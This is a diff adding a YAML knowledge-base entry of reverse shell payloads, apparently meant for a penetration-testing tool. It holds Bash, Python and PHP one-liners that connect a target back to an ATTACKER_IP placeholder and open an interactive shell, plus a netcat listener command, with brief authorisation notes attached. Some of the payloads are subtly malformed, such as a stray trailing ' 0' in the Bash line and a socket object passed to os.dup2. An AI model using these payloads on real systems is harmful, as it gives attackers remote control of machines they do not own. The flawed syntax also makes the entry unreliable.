@@ -1,0 +1,35 @@
+id: payload-reverse-shell
+version: "1.3.0"
+title: "Reverse Shell Payload"
+category: payload-knowledge
+summary: "Common reverse shell payloads for various interpreters."
+tags: ["payload", "reverse-shell", "network"]
+safety_notes: ["Only use reverse shells in authorized engagement contexts", "Ensure outbound network egress is permitted and observed in rules of engagement"]
+provenance:
+  source: "initial-knowledge-base-setup"
+  curated_by: "system-bootstrap"
+  curated_at: "2026-01-01T00:00:00Z"
+content: |
+  Reverse shells are used to establish an outbound connection from the target to the
+  attacker's machine. Choose the payload based on the target's interpreter and network
+  configuration.
+
+  Bash (netcat):
+    bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/ATTACKER_PORT 0'
+
+  Python:
+    python3 -c "import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((('ATTACKER_IP'),('ATTACKER_PORT')));os.dup2(s,0);os.dup2(s,1);os.dup2(s,2);p=subprocess.call([('/bin/sh'),('-i')]);"
+
+  PHP:
+    php -r '$s=fsockopen("ATTACKER_IP",ATTACKER_PORT);exec("/bin/sh -i <&3 >&3 2>&3");'
+
+  Netcat (listen mode on attacker):
+    nc -lvnp LISTENER_PORT
+
+  Important:
+  - Ensure outbound TCP is allowed from the target network
+  - Firewall rules may block reverse shell connections
+  - Some environments sandbox or restrict network egress
+  - Always test in a controlled, isolated environment
+metadata:
+  knowledge_test: true
